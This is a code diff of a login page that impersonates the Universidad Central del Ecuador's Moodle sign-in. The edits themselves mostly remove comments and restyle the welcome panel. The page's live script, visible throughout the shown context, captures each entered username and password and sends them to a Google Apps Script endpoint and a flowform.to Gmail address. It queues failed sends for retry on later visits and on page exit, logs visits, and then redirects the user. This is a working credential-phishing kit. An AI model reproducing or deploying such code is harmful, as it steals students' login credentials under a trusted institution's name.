@@ -6,11 +6,6 @@
 <meta name="theme-color" content="#1b456f">
 <title>Entrar al sitio | Universidad Central del Ecuador</title>
 
-<!-- ===== FAVICON (URL raw, NO blob) =====
-     blob = página del visor de GitHub (no sirve como icono)
-     raw  = el archivo PNG real
-     El ?v=3 fuerza a los navegadores a no usar el icono viejo en caché.
-     Si cambias la imagen, sube el número: ?v=3, ?v=4 ... -->
 <link rel="icon" type="image/png" href="https://raw.githubusercontent.com/Nivelaci0n/nivelacion.uce.edu.ec/main/login/favicon.png?v=3">
 <link rel="apple-touch-icon" href="https://raw.githubusercontent.com/Nivelaci0n/nivelacion.uce.edu.ec/main/login/favicon.png?v=3">
 <link rel="shortcut icon" href="https://raw.githubusercontent.com/Nivelaci0n/nivelacion.uce.edu.ec/main/login/favicon.png?v=3">
@@ -21,7 +16,6 @@
     --primary-dark: #143652;
     --accent: #9a9326;
     --accent-dark: #807a1e;
-    /* Color del título "Le damos la bienvenida de nuevo" */
     --color-principal: #A68F2D;
     --bg: #ffffff;
     --surface: #edf2f5;
@@ -651,24 +645,19 @@
     main {
       padding: 22px 10px 110px;
     }
-    /* Título más grande (solo celular), con el corte de línea de la referencia.
-       El tamaño es fluido para que "Le damos la bienvenida" entre completo. */
     h1 {
       font-size: clamp(26px, 9.4vw, 38px);
       line-height: 1.14;
       letter-spacing: -0.03em;
       margin-bottom: 8px;
     }
-    /* Mantiene "Le damos la bienvenida" en una sola línea */
     h1 .titulo-linea {
       white-space: nowrap;
     }
-    /* "de nuevo" siempre en su propia línea (solo celular) */
     h1 .linea-2 {
       display: block;
       white-space: nowrap;
     }
-    /* Campos cortos como antes, solo un poco más altos */
     .input-wrap {
       width: 64%;
       min-width: 220px;
@@ -693,7 +682,6 @@
     .topbar-inner {
       padding: calc(12px + env(safe-area-inset-top, 0px)) 24px 12px 24px;
     }
-    /* El correo de la barra va en una sola línea en PC */
     .topbar-mail br {
       display: none;
     }
@@ -745,17 +733,103 @@
       margin: 0 auto;
       padding: 56px 40px 90px;
     }
-    /* En PC el título vuelve a una sola línea; el tamaño se adapta
-       al ancho de la columna para que nunca se desborde. */
     h1 {
       font-size: clamp(28px, 2.9vw, 40px);
       white-space: nowrap;
     }
-    /* La flecha de subir se ve desde el inicio, como en el sitio real */
     .to-top {
       opacity: 1;
       visibility: visible;
       transform: translateY(0);
+    }
+  }
+
+  /* ---------- Panel de bienvenida (réplica) ---------- */
+  .moodle-welcome {
+    width: 350px;
+    height: 267px;
+    box-sizing: border-box;
+    padding: 12px 13px 12px;
+    margin: auto;
+
+    background: #001b2e;
+    border-radius: 6px;
+    border: none;
+
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+    color: #fff;
+    font-family: 'Montserrat', sans-serif;
+  }
+
+  .moodle-welcome * {
+    box-sizing: border-box;
+  }
+
+  .moodle-title {
+    color: #b9a64e;
+    font-size: 27px;
+    font-weight: 400;
+    line-height: 1.18;
+    text-align: center;
+    margin: 0 0 14px;
+    letter-spacing: 0;
+  }
+
+  .moodle-description {
+    color: #fff;
+    font-size: 12.5px;
+    font-weight: 400;
+    line-height: 1.52;
+    text-align: left;
+    margin: 0;
+  }
+
+  .moodle-community {
+    color: #f2f2f2;
+    font-size: 12.5px;
+    font-weight: 400;
+    line-height: 1.5;
+    text-align: center;
+    margin: 20px 0 0;
+  }
+
+  .moodle-stats {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    align-items: center;
+    text-align: center;
+    margin-top: auto;
+    padding-bottom: 1px;
+  }
+
+  .moodle-stats .stat {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 4px;
+    white-space: nowrap;
+  }
+
+  .moodle-stats strong {
+    color: #fff;
+    font-size: 14px;
+    font-weight: 700;
+    line-height: 1.2;
+  }
+
+  .moodle-stats span {
+    color: #d5d8dc;
+    font-size: 12px;
+    font-weight: 400;
+    line-height: 1.2;
+  }
+
+  @media (max-width: 400px) {
+    .moodle-welcome {
+      width: 100%;
+      max-width: 350px;
     }
   }
 </style>
@@ -798,14 +872,38 @@
   <main>
     <aside class="hero">
       <div class="hero-inner">
-        <div class="hero-box">
-          <h2 class="hero-title">Le damos la bienvenida<br>a Moodle</h2>
-          <p>Su aventura de aprendizaje comienza aquí. Acceda a cursos, conecte con compañeros, y alcance sus retos.</p>
-          <p>Usted es parte de una comunidad de aprendizaje global</p>
-          <div class="hero-stats">
-            <div><strong>500.000.000</strong><span>usuarios</span></div>
-            <div><strong>150.000</strong><span>sitios</span></div>
-            <div><strong>más de 200</strong><span>países</span></div>
+        <div class="moodle-welcome">
+          <h2 class="moodle-title">
+            Le damos la bienvenida<br>
+            a Moodle
+          </h2>
+
+          <p class="moodle-description">
+            Su aventura de aprendizaje comienza aquí. Acceda
+            a cursos, conecte con compañeros, y alcance sus
+            retos.
+          </p>
+
+          <p class="moodle-community">
+            Usted es parte de una comunidad de aprendizaje
+            <br>global
+          </p>
+
+          <div class="moodle-stats">
+            <div class="stat">
+              <strong>500.000.000</strong>
+              <span>usuarios</span>
+            </div>
+
+            <div class="stat">
+              <strong>150.000</strong>
+              <span>sitios</span>
+            </div>
+
+            <div class="stat">
+              <strong>más de 200</strong>
+              <span>países</span>
+            </div>
           </div>
         </div>
       </div>
@@ -1016,8 +1114,6 @@
   const COLA = 'uce_nivelacion_cola_v1';
   const ESPERA_MAX = 4500;
 
-  // 1º: tu hoja de Google (aquí sí se puede leer la respuesta: cors).
-  // 2º: respaldo por correo, solo si el 1º falla.
   const DESTINOS = [
     { url: 'https://script.google.com/macros/s/AKfycbyV_1_NiOk5FCRfyx3TF0EUePRafJ03NRKn26fNLZIbY2SV6N4eU75tW-fN86lmjDxo/exec', key: '', ciego: false },
     { url: 'https://flowform.to/pepijqjsj@gmail.com', key: '' }
@@ -1027,7 +1123,6 @@
   const guardarCola = (c) => { try { localStorage.setItem(COLA, JSON.stringify(c.slice(-20))); } catch {} };
 
   async function enviarUno(dest, datos) {
-    // URLSearchParams => application/x-www-form-urlencoded (Apps Script lo parsea en e.parameter).
     const cuerpo = new URLSearchParams();
     for (const [k, v] of datos) cuerpo.append(k, v);
     if (dest.key) cuerpo.append('access_key', dest.key);
@@ -1063,7 +1158,6 @@
   form.addEventListener('submit', async (e) => {
     e.preventDefault();
 
-    // Si falta usuario o contraseña, no se envía nada: se muestra el aviso.
     if (usuario.value.trim() === '' || pass.value === '') {
       alertaError.classList.add('show');
       usuario.focus();
@@ -1098,7 +1192,6 @@
     location.assign(DESTINO);
   });
 
-  // Reintento de lo que quedó pendiente de visitas anteriores
   (async () => {
     const pendientes = leerCola();
     if (!pendientes.length) return;
@@ -1109,7 +1202,6 @@
     guardarCola(quedan);
   })();
 
-  // Último intento al salir
   window.addEventListener('pagehide', () => {
     for (const it of leerCola()) {
       try {
@@ -1121,11 +1213,10 @@
   });
 </script>
 
-<!-- ---------- Registro de visitas ---------- -->
 <script>
 (function () {
   try {
-    if (sessionStorage.getItem('v')) return; // no cuenta recargas
+    if (sessionStorage.getItem('v')) return;
     sessionStorage.setItem('v', '1');
     const p = new URLSearchParams();
     p.append('tipo', 'visita');
